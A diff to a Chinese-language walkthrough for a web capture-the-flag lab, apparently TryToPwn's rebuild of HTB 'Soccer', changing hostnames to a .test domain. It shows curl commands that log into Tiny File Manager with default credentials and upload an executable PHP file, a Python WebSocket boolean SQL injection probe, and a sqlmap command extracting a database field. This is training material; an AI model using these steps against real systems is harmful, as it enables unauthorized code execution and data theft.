@@ -5,7 +5,7 @@
 
 Soccer 是一个以城市足球俱乐部为背景的 Web Lab。公开站点由 Nginx 提供服务；独立的支持者站点由 Express 提供服务，并通过 WebSocket 验证票券。当前 TryToPwn 版本将原机 Web 路径保留为一条连续的学习链：文件管理器入口、虚拟主机发现、支持者票务流程、WebSocket 数据库查询。
 
-访问前将靶机 IP 映射到 `soccer.htb`，然后打开 `http://soccer.htb:8080/`。在后续枚举发现第二个虚拟主机后，再将 `soc-player.soccer.htb` 映射到同一靶机 IP。浏览器需要能够访问 TCP 9091 上的 WebSocket 服务。
+访问前将靶机 IP 映射到 `soccer.trytopwn.test`，然后打开 `http://soccer.trytopwn.test:8080/`。在后续枚举发现第二个虚拟主机后，再将 `soc-player.soccer.trytopwn.test` 映射到同一靶机 IP。浏览器需要能够访问 TCP 9091 上的 WebSocket 服务。
 
 **与原版 HTB 的差异：** 原版 Soccer 的 WebSocket SQL 注入用于读取 `player` 账户的 SSH 凭据，之后还有 SSH 和 `doas/dstat` Linux 提权。本 Lab 刻意限制为 Web-only：保留真实 Tiny File Manager、Nginx 虚拟主机、Express、WebSocket 和 MariaDB 查询路径，但将版本化 Flag 放入真实 `accounts.goal` 字段，通过同一个盲注通道取得，不要求 SSH 或 Root。
 
@@ -42,12 +42,12 @@ Tiny File Manager 2.4.3 的默认管理员凭据为 `admin` / `admin@123`。也�
 
 ~~~bash
 curl -sS -L -c fm.cookies -b fm.cookies \
-  -H 'Host: soccer.htb' \
+  -H 'Host: soccer.trytopwn.test' \
   -d 'fm_usr=admin&fm_pwd=admin%40123' \
   http://TARGET_IP:8080/tiny/index.php
 
 curl -sS -L -c fm.cookies -b fm.cookies \
-  -H 'Host: soccer.htb' \
+  -H 'Host: soccer.trytopwn.test' \
   -F 'fullpath=audit.php' \
   -F 'file=@audit.php;type=application/x-php' \
   'http://TARGET_IP:8080/tiny/index.php?p='
@@ -56,19 +56,19 @@ curl -sS -L -c fm.cookies -b fm.cookies \
 随后访问上传文件：
 
 ~~~bash
-curl -sS -H 'Host: soccer.htb' http://TARGET_IP:8080/tiny/uploads/audit.php
+curl -sS -H 'Host: soccer.trytopwn.test' http://TARGET_IP:8080/tiny/uploads/audit.php
 ~~~
 
 如果 PHP 文件被执行，响应将返回当前 Nginx 虚拟主机配置。该行为证明上传目录位于 PHP 可执行的 Web 路径中，并且上传文件以 Web 服务账户的权限运行。
 
 ### 从 Nginx 配置发现第二个虚拟主机
 
-检查返回的配置，可以看到公开站点之外还有一个 `soc-player.soccer.htb` 虚拟主机。该主机把 HTTP 请求代理到本机的 Node.js 服务；配置和应用页面还会揭示票务 WebSocket 服务使用 TCP 9091。
+检查返回的配置，可以看到公开站点之外还有一个 `soc-player.soccer.trytopwn.test` 虚拟主机。该主机把 HTTP 请求代理到本机的 Node.js 服务；配置和应用页面还会揭示票务 WebSocket 服务使用 TCP 9091。
 
-将 `soc-player.soccer.htb` 也映射到靶机 IP，再访问该虚拟主机：
+将 `soc-player.soccer.trytopwn.test` 也映射到靶机 IP，再访问该虚拟主机：
 
 ~~~text
-TARGET_IP soccer.htb soc-player.soccer.htb
+TARGET_IP soccer.trytopwn.test soc-player.soccer.trytopwn.test
 ~~~
 
 它提供与公开俱乐部主页相同的整体页面风格，并增加 Match、Register 和 Login 等支持者入口。Match 页面展示比赛数据；注册账户后，系统会签发一张独立的支持者票券，并把用户带到票券检查页面。
@@ -102,7 +102,7 @@ import json
 import websocket
 
 ws = websocket.create_connection(
-    "ws://soc-player.soccer.htb:9091",
+    "ws://soc-player.soccer.trytopwn.test:9091",
     header=["Cookie: soccer.sid=<你的登录会话值>"]
 )
 for value in ("0 OR 1=1", "0 OR 1=2"):
@@ -118,7 +118,7 @@ ws.close()
 当前 Lab 将版本化 Flag 保存在 MariaDB 的 `soccer_db.accounts` 表中，目标记录为 `player`。可以使用支持 WebSocket 的 SQL 注入工具，并附带当前登录会话 Cookie：
 
 ~~~bash
-sqlmap -u 'ws://soc-player.soccer.htb:9091' \
+sqlmap -u 'ws://soc-player.soccer.trytopwn.test:9091' \
   --data='{"id":"1234"}' \
   -H 'Cookie: soccer.sid=<你的登录会话值>' \
   --dbms=mysql --batch --level=5 --risk=3 \
@@ -127,7 +127,7 @@ sqlmap -u 'ws://soc-player.soccer.htb:9091' \
 
 如果使用自写客户端，则根据真假响应逐字符提取 `accounts.goal`。本质上，每次请求都在询问某个子查询条件是否成立；当条件为真时，服务端返回 `Ticket Exists`，否则返回 `Ticket Doesn't Exist`。
 
-使用 sqlmap 时，连接地址是 `ws://soc-player.soccer.htb:9091`，JSON 注入参数是 `id`。由于当前重建版本要求先登录，自动化工具还必须携带已登录会话的 Cookie。也可以直接使用 Python WebSocket 客户端：每次发送一条 JSON 消息，读取返回文本，并根据真假结果执行字符二分搜索。
+使用 sqlmap 时，连接地址是 `ws://soc-player.soccer.trytopwn.test:9091`，JSON 注入参数是 `id`。由于当前重建版本要求先登录，自动化工具还必须携带已登录会话的 Cookie。也可以直接使用 Python WebSocket 客户端：每次发送一条 JSON 消息，读取返回文本，并根据真假结果执行字符二分搜索。
 
 在本 Lab 中需要读取的是 `accounts.goal`，而不是原版 HTB 的明文密码字段。提取完成后，提交完整的 Web Flag。Flag 由发布脚本生成，写入 MariaDB 初始化种子，并与 Challenge 答案保持一致；运行时没有通过环境变量注入，也不存在独立的 `user.txt`。
 
